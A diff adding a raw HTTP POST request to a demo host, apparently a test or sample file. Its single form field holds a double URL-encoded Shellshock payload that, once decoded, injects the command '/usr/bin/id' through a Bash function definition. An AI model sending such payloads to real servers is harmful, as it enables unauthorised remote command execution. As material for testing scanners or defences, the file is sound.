@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 72
+Connection: close
+
+name=%2528%2529%2B%257B%2B%253A%253B%257D%253B%2B%252Fusr%252Fbin%252Fid
